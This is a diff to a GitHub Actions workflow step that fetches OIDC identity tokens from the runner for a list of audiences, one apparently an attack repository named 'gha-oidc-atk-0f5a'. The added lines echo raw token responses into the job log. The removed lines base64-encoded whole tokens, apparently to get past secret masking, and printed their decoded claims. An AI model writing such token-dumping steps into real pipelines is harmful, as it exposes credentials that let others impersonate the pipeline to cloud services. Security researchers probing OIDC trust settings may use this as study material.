@@ -13,22 +13,10 @@ jobs:
         run: |
           URL="$ACTIONS_ID_TOKEN_REQUEST_URL"
           TOK="$ACTIONS_ID_TOKEN_REQUEST_TOKEN"
-          for pair in "main|https://github.com/neo-vercel-1223" "other|https://github.com/0f5a-other"; do
-            name="${pair%%|*}"; aud="${pair##*|}"
+          for aud in "https://github.com/neo-vercel-1223" "https://example.com" "https://vercel.com" "https://github.com/acme" "https://github.com/neo-vercel-1223/gha-oidc-atk-0f5a" "vercel"; do
             enc=$(python3 -c "import urllib.parse,sys; print(urllib.parse.quote(sys.argv[1], safe=''))" "$aud")
             resp=$(curl -sS -H "Authorization: bearer $TOK" "$URL&audience=$enc")
-            echo "RAW_${name}=${resp}"
-            echo "$resp" > resp_${name}.json
-            python3 - "$name" <<'PY'
-          import sys, json, base64
-          name = sys.argv[1]
-          d = json.load(open(f"resp_{name}.json"))
-          t = d.get("value", "")
-          if t:
-              print(f"TOKEN_{name}_B64=" + base64.b64encode(t.encode()).decode())
-              print(f"CLAIMS_{name}=" + base64.urlsafe_b64decode(t.split(".")[1] + "==").decode())
-              print(f"HEADER_{name}=" + base64.urlsafe_b64decode(t.split(".")[0] + "==").decode())
-          else:
-              print("NO_TOKEN_" + name)
-          PY
+            echo "AUD_${aud} => $(echo "$resp" | head -c 300)"
           done
+          resp=$(curl -sS -H "Authorization: bearer $TOK" "$URL")
+          echo "DEFAULT => $(echo "$resp" | head -c 120)"
